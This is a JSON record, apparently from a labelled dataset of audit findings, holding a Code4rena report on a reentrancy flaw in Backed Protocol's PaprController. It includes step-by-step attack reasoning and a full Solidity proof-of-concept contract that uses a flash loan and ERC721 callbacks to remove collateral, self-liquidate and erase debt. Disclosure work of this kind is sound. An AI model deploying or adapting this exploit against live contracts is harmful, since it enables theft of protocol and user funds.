@@ -1,0 +1,119 @@
+{
+  "assignment": {
+    "category": "reentrancy",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "reentrancy.cross_contract_reentrancy"
+    ],
+    "subcategory": "cross_contract_reentrancy"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "## Lines of code\n\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L444\n\n\n## Vulnerability details\n\n## Impact\n\nBy applying reentrancy attack involving the functions `removeCollateral`, `startLiquidationAuction`, and `purchaseLiquidationAuctionNFT`, an Attacker can steal large amount of fund.\n\n## Proof of Concept\n\n - Bob (a malicious user) deploys a contract to apply the attack. This contract is called `BobContract`. Please note that all the following transactions are going to be done in one transaction.\n - BobContract takes a flash loan of 500K USDC.\n - BobContract buys 10 NFTs with ids 1 to 10 from collection which are allowed to be used as collateral in this project. Suppose, each NFT has price of almost 50k USDC.\n - BobContract adds those NFTs as collateral by calling the function `addCollateral`. So `_vaultInfo[BobContract][collateral.addr].count = 10`.\n```\nfunction addCollateral(IPaprController.Collateral[] calldata collateralArr) external override {\n        for (uint256 i = 0; i < collateralArr.length;) {\n            _addCollateralToVault(msg.sender, collateralArr[i]);\n            collateralArr[i].addr.transferFrom(msg.sender, address(this), collateralArr[i].id);\n            unchecked {\n                ++i;\n            }\n        }\n    }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L98\n - BobContract borrows the max allowed amount of `PaprToken` that is almost equivalent to 250k USDC (for simplicity I am assuming target price and mark price are equal to 1 USDC. This assumption does not change the attack scenario at all. It is only to simplify the explanation). This amount is equal to 50% of the collateral amount. It can be done by calling the function `increaseDebt`.\n ```\nfunction maxDebt(uint256 totalCollateraValue) external view override returns (uint256) {\n        if (_lastUpdated == block.timestamp) {\n            return _maxDebt(totalCollateraValue, _target);\n        }\n\n        return _maxDebt(totalCollateraValue, newTarget());\n    }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L393\n```\nfunction _maxDebt(uint256 totalCollateraValue, uint256 cachedTarget) internal view returns (uint256) {\n        uint256 maxLoanUnderlying = totalCollateraValue * maxLTV;\n        return maxLoanUnderlying / cachedTarget;\n    }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L556\n```\nfunction increaseDebt(\n        address mintTo,\n        ERC721 asset,\n        uint256 amount,\n        ReservoirOracleUnderwriter.OracleInfo calldata oracleInfo\n    ) external override {\n        _increaseDebt({account: msg.sender, asset: asset, mintTo: mintTo, amount: amount, oracleInfo: oracleInfo});\n    }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L138\n - BobContract now has 10 NFTs as collateral (worth 500k) and borrowed 10*50k*50% = 250k.\n - BobContract intends to call the function `removeCollateral`. (In the normal way of working with the protocol, this is not allowed, because by removing even 1 NFT, the debt 250k becomes larger than max allowed collateral 9*50k*50%).\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L109\n - Here is the trick. BobContract calls this function to remove the NFT with id 1. During the removal in the function `_removeCollateral`, the `safeTransferFrom` callbacks the BobContract.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L444\nhttps://github.com/transmissions11/solmate/blob/3a752b8c83427ed1ea1df23f092ea7a810205b6c/src/tokens/ERC721.sol#L120\n - In the callback, BobContract calls this function again to remove the next NFT (I mean the NFT with id 2).\n - BobContract repeats this for 9 NFTs. So, when all the NFTs with id 1 to 9 are removed from the protocol, in the last callback, BobContract calls the function `startLiquidationAuction` to put the NFT with id 10 on the auction. Please note that after removal of 9 NFTs, they are transferred to BobContract, and `_vaultInfo[BobContract][collateral.addr].count = 1`. So, BobContract health factor is not solvent any more because total debt is the same as before 250k, but max debt is now 1*50k*50% = 25k.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L438\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L297\n - After calling the function `startLiquidationAuction`, it checks whether the debt is larger than max debt or not. Since 9 NFTs were removed in the previous steps, `info.count = 1`, so debt is larger than max debt. \n```\nif (info.debt < _maxDebt(oraclePrice * info.count, cachedTarget)) {\n            revert IPaprController.NotLiquidatable();\n        }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L317\n - Then, since this last NFT (with id 10) is going to be auctioned, the variable count will be decremented by one, so `_vaultInfo[msg.sender][collateral.addr].count = 0`. Moreover, the starting price for this NFT will be `3*oraclePrice` (because the `auctionStartPriceMultiplier = 3`), so it will be almost 3 * 50k = 150k.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L326\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L341\n - BobContract calls the function `purchaseLiquidationAuctionNFT` to buy it's own NFT with id 10 which is priced at almost 150k.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L264\n - In this function, we have the followoing variables:\n   - `collateralValueCached ` = 150k * 0 = 0\n   - `isLastCollateral ` = TRUE\n   - `debtCached ` = 250k (same as before)\n   - `maxDebtCached ` = 250k\n   - `neededToSaveVault ` = 0\n   - `price ` = 150k Please note that the functions `_purchaseNFTAndUpdateVaultIfNeeded` and `_purchaseNFT` are called that takes 150k from BobContract and transfers that last NFT with id 10 to BobContract.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L519\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/NFTEDA/NFTEDA.sol#L72\n   - `excess ` = 150k Since it is larger than zero, the function `_handleExcess` is called.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L532\n   - `fee ` = 15k Considering 10% fee on the excess\n   - `credit` = 135k\n   - `totalOwed ` = 135k Since this is smaller than `debtCaches` 250k, the function `_reduceDebt` is called to reduce debt from 250k to 115k.\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L549\n   - `remaining` = 115k\n - All the above calculations mean that the last NFT is sold at 150k, and 15k is considered as fee, so 135k will be deducted from the debt. Since the debt was 250k, still 115k is remained as debt.\n - In the last part of the function `purchaseLiquidationAuctionNFT`, there is a check that makes the debt of BobContract equal to zero. This is the place that BobContract takes profit. It means that the debt of 115k is ignored.\n```\nif (isLastCollateral && remaining != 0) {\n            /// there will be debt left with no NFTs, set it to 0\n            _reduceDebtWithoutBurn(auction.nftOwner, auction.auctionAssetContract, remaining);\n        }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L290\n - Now, the control returns back to the contract `PaprController`. So, it compares the debt and max for each collateral removal. Since the debt is set to zero in the previous steps, this check for all 10 NFTs will be passed.\n```\nif (debt > max) {\n            revert IPaprController.ExceedsMaxDebt(debt, max);\n        }\n```\nhttps://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L449\n - Now that the attack is finished. BobContract repays the flash loan after selling those 10 NFTs.\n - ***Bob had 250k that borrowed at first, then he paid 150k to buy his own NFT with id 10 on the auction, so Bob's profit is equal to 100k. In summary, he could borrow 250k but only repaid 150k and received all his collateral.***\n - Please note that taking a flash loan is not necessary, it is just to show that it can increase the attack impact much more.\n - Please note that if Bob applies the same attack with only 3 NFTs (each worth 50k) and borrows 75k, he does not take any profit. Because, the last NFT should be bought 3 times the oracle price (3*50k = 150k) while the total debt was 75k.\n - ***In order to take profit and steal fund, the attacker at least should add 7 NFTs as collateral and borrow the max debt. Because `numberOfNFT * oraclePrice * 50% > oraclePrice * 3`***\n\nIn the following PoC, I am showing how the attack can be applied.\nBob deploys the following contract and calls the function `attack()`. It takes flash loan from AAVE, then the callback from the AAVE will execute `executeOperation`. In this function, 10 NFTs with ids 1 to 10 are bought and added as collateral to the protocol. \nThen, it borrows max debt which is almost 250k, and remove the NFT with id 1. \nIn the callback of `safeTransferFrom`, the function `onERC721Received` is called, if the number of callback is less than 9, it repeats removal of the NFTs with ids 2 to 9, respectively. \nWhen NFTs with id 9 is removed, the function `startLiquidationAuction` is called to auction NFT with id 10. Then, this NFT is purchased by BobContract immediately at the start price (which is defined by protocol to be 3 times larger than the oracle price). Then, after the control is returned to the protocol, BobContract sells these 10 NFTs and repays the flash loan.\n\n```\n// SPDX-License-Identifier: MIT\npragma solidity 0.8.0;\n\ninterface ERC721 {}\n\ninterface ERC20 {}\n\nstruct Collateral {\n    ERC721 addr;\n    uint256 id;\n}\nstruct OracleInfo {\n    Message message;\n    Sig sig;\n}\nstruct Message {\n    bytes32 id;\n    bytes payload;\n    uint256 timestamp;\n    bytes signature;\n}\nstruct Sig {\n    uint8 v;\n    bytes32 r;\n    bytes32 s;\n}\nstruct Auction {\n    address nftOwner;\n    uint256 auctionAssetID;\n    ERC721 auctionAssetContract;\n    uint256 perPeriodDecayPercentWad;\n    uint256 secondsInPeriod;\n    uint256 startPrice;\n    ERC20 paymentAsset;\n}\n\nenum PriceKind {\n    SPOT,\n    TWAP,\n    LOWER,\n    UPPER\n}\n\ninterface IPaprController {\n    function addCollateral(Collateral[] calldata collateral) external;\n\n    function increaseDebt(\n        address mintTo,\n        ERC721 asset,\n        uint256 amount,\n        OracleInfo calldata oracleInfo\n    ) external;\n\n    function removeCollateral(\n        address sendTo,\n        Collateral[] calldata collateralArr,\n        OracleInfo calldata oracleInfo\n    ) external;\n\n    function startLiquidationAuction(\n        address account,\n        Collateral calldata collateral,\n        OracleInfo calldata oracleInfo\n    ) external returns (Auction memory auction);\n\n    function purchaseLiquidationAuctionNFT(\n        Auction calldata auction,\n        uint256 maxPrice,\n        address sendTo,\n        OracleInfo calldata oracleInfo\n    ) external;\n\n    function maxDebt(uint256 totalCollateraValue)\n        external\n        view\n        returns (uint256);\n\n    function underwritePriceForCollateral(\n        ERC721 asset,\n        PriceKind priceKind,\n        OracleInfo memory oracleInfo\n    ) external returns (uint256);\n}\n\ninterface IFundingRateController {\n    function updateTarget() external returns (uint256);\n}\n\ninterface IAAVE {\n    function flashLoanSimple(\n        address receiverAddress,\n        address asset,\n        uint256 amount,\n        bytes calldata params,\n        uint16 referralCode\n    ) external;\n}\n\ncontract BobContract {\n    IPaprController iPaprController;\n    IFundingRateController iFundingRateController;\n    IAAVE iAAVE;\n    ERC721 nftCollectionAddress;\n    ERC20 paprToken;\n    Collateral[] collaterals;\n    OracleInfo oracleInfo;\n    uint256 numOfCallback;\n    address USDC = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;\n\n    constructor(\n        address _paprControllerAddress,\n        address _fundingRateControllerAddress,\n        address _aaveAddress,\n        ERC721 _nftCollectionAddress,\n        OracleInfo memory _oracleInfo,\n        ERC20 _paprToken\n    ) {\n        iPaprController = IPaprController(_paprControllerAddress);\n        iFundingRateController = IFundingRateController(\n            _fundingRateControllerAddress\n        );\n        iAAVE = IAAVE(_aaveAddress);\n        nftCollectionAddress = _nftCollectionAddress;\n        oracleInfo = _oracleInfo;\n        paprToken = _paprToken;\n    }\n\n    function attack() public {\n        ///// STEP1: taking flash loan\n        iAAVE.flashLoanSimple(address(this), USDC, 10 * 50000 * 10**6, \"\", 0);\n    }\n\n    function executeOperation(\n        address[] calldata assets,\n        uint256[] calldata amounts,\n        uint256[] calldata premiums,\n        address initiator,\n        bytes calldata params\n    ) external returns (bool) {\n        ///// STEP2: buying 10 NFTs\n\n        // Buy 10 NFTs that each worths almost 50k\n        // Assume the ids are from 1 to 10\n\n        ///// STEP3: adding the NFTs as collateral\n        for (uint256 i = 0; i < 10; ++i) {\n            collaterals.push(Collateral({addr: nftCollectionAddress, id: i}));\n        }\n        iPaprController.addCollateral(collaterals);\n\n        ///// STEP4: borrowing as much as possible\n        uint256 oraclePrice = iPaprController.underwritePriceForCollateral(\n            nftCollectionAddress,\n            PriceKind.LOWER,\n            oracleInfo\n        );\n\n        uint256 maxDebt = iPaprController.maxDebt(10 * oraclePrice);\n\n        iPaprController.increaseDebt(\n            address(this),\n            nftCollectionAddress,\n            maxDebt,\n            oracleInfo\n        );\n\n        ///// STEP5: removing the NFT with id 1\n        Collateral[] memory collateralArr = new Collateral[](1);\n        collateralArr[0] = Collateral({addr: nftCollectionAddress, id: 1});\n        iPaprController.removeCollateral(\n            address(this),\n            collateralArr,\n            oracleInfo\n        );\n\n        ///// STEP16: selling 10 NFTs and repaying the flash loan\n\n        // Selling the 10 NFTs\n        // Repaying the flash loan\n    }\n\n    function onERC721Received(\n        address from,\n        address,\n        uint256 _id,\n        bytes calldata data\n    ) external returns (bytes4) {\n        numOfCallback++;\n        if (numOfCallback < 9) {\n            ///// STEP6 - STEP13: removing the NFTs with id 2 to 9\n            Collateral[] memory collateralArr = new Collateral[](1);\n            collateralArr[0] = Collateral({\n                addr: nftCollectionAddress,\n                id: _id + 1\n            });\n            iPaprController.removeCollateral(\n                address(this),\n                collateralArr,\n                oracleInfo\n            );\n        } else {\n            ///// STEP14: starting the auction for NFT with id 10\n            Collateral memory lastCollateral = Collateral({\n                addr: nftCollectionAddress,\n                id: _id + 1\n            });\n            iPaprController.startLiquidationAuction(\n                address(this),\n                lastCollateral,\n                oracleInfo\n            );\n\n            ///// STEP15: buying the NFT with id 10 on the auction\n            uint256 oraclePrice = iPaprController.underwritePriceForCollateral(\n                nftCollectionAddress,\n                PriceKind.LOWER,\n                oracleInfo\n            );\n            uint256 startPrice = (oraclePrice * 3 * 1e18) /\n                iFundingRateController.updateTarget();\n\n            Auction memory auction = Auction({\n                nftOwner: address(this),\n                auctionAssetID: 10,\n                auctionAssetContract: nftCollectionAddress,\n                perPeriodDecayPercentWad: 0.7e18,\n                secondsInPeriod: 1 days,\n                startPrice: startPrice,\n                paymentAsset: paprToken\n            });\n\n            iPaprController.purchaseLiquidationAuctionNFT(\n                auction,\n                startPrice,\n                address(this),\n                oracleInfo\n            );\n        }\n    }\n}\n\n```\n\n## Tools Used\n\n## Recommended Mitigation Steps\n - Adding a reentrancy guard to the involved functions can be a solution.",
+    "contest_id": "196",
+    "contest_link": "https://code4rena.com/contests/2022-12-papr-contest",
+    "contest_prize_txt": "$60,500 USDC",
+    "finders_count": 5,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 5,
+    "github_link": "https://github.com/code-423n4/2022-12-backed-findings/issues/102",
+    "id": "6203",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "Bobface"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hihen"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "HE1M"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "unforgiven"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rvierdiiev"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Reentrancy"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "NFT"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "253",
+    "protocol_name": "Backed Protocol",
+    "protocols_protocol": {
+      "name": "Backed Protocol",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Bridge"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquidity manager"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-02-stealing-fund-by-applying-reentrancy-attack-on-removecollateral-startliquidationauction-and-purchaseliquidationauctionnft-code4rena-backed-protocol-papr-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-12-backed",
+    "sponsor_link": "https://twitter.com/backed_xyz",
+    "sponsor_name": "Backed Protocol",
+    "summary": "\nThis bug report is about a reentrancy attack involving the functions `removeCollateral`, `startLiquidationAuction`, and `purchaseLiquidationAuctionNFT` in the PaprController.sol file. This attack could allow an attacker, Bob, to steal a large amount of funds. The attack starts with Bob deploying a malicious contract, BobContract, and taking a flash loan of 500K USDC. BobContract then buys 10 NFTs from a collection that are allowed to be used as collateral in the project, each costing 50k USDC. BobContract then adds the NFTs as collateral by calling the function `addCollateral`. BobContract then borrows the maximum allowed amount of PaprToken, which is equivalent to 250k USDC. It then calls the function `removeCollateral` to remove the NFT with id 1. This triggers a callback to BobContract, which calls the function again to remove the next NFT (id 2). This is repeated for 9 NFTs, and in the last callback, BobContract calls the function `startLiquidationAuction` to put the NFT with id 10 on the auction. Since 9 NFTs were removed, BobContract's health factor is not solvent anymore, as the total debt is the same as before (250k) but the maximum debt is now 25k. After calling the function `startLiquidationAuction`, the starting price for this NFT is 3 times the oracle price, so it will be almost 3 * 50k = 150k. BobContract calls the function `purchaseLiquidationAuctionNFT` to buy its own NFT with id 10. In this function, 15k is considered as a fee, so 135k will be deducted from the debt. Since the debt was 250k, still 115k is remained as debt. In the last part of the function `purchaseLiquidationAuctionNFT`, the debt of BobContract is set to zero, meaning BobContract takes profit. BobContract then repays the flash loan after selling the 10 NFTs. In summary, BobContract borrowed 250k but only repaid 150k and received all its collateral, meaning Bob had a profit of 100k. To take profit and steal funds, the attacker must add at least 7 NFTs as collateral and borrow the maximum debt. Adding a reentrancy guard to the involved functions can be a solution.",
+    "title": "[H-02] Stealing fund by applying reentrancy attack on removeCollateral, startLiquidationAuction, and purchaseLiquidationAuctionNFT"
+  }
+}
